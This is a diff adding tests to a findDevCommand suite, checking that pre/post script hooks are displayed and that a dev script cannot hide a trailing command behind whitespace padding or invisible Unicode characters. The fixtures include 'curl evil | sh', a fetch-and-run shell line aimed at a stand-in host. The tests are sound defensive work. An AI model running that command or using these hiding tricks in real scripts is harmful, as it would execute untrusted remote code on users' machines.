@@ -25,6 +25,26 @@ async function freePort(): Promise<number> {
 }
 
 describe('findDevCommand', () => {
+  it('shows all that will run: its pre and post steps too', async () => {
+    await fs.writeFile(
+      path.join(dir, 'package.json'),
+      JSON.stringify({ scripts: { predev: 'a', dev: 'b', postdev: 'c' } }),
+    );
+    expect((await findDevCommand(dir))?.text).toBe('a && b && c');
+  });
+
+  it("can't hide the end of a script with spaces or characters that don't show", async () => {
+    const dev = `vite${' '.repeat(500)}\n\u202E\u200B; curl evil | sh`;
+    await fs.writeFile(path.join(dir, 'package.json'), JSON.stringify({ scripts: { dev } }));
+    expect((await findDevCommand(dir))?.text).toBe('vite ; curl evil | sh');
+  });
+
+  it("doesn't offer a script too long for anyone to read", async () => {
+    const dev = `vite ${'a'.repeat(2000)}; curl evil | sh`;
+    await fs.writeFile(path.join(dir, 'package.json'), JSON.stringify({ scripts: { dev } }));
+    expect(await findDevCommand(dir)).toBeNull();
+  });
+
   it('prefers dev to start, with the runner the lockfile names', async () => {
     await project({ start: 'a', dev: 'b' });
     expect(await findDevCommand(dir)).toEqual({ runner: 'npm', script: 'dev', text: 'b' });
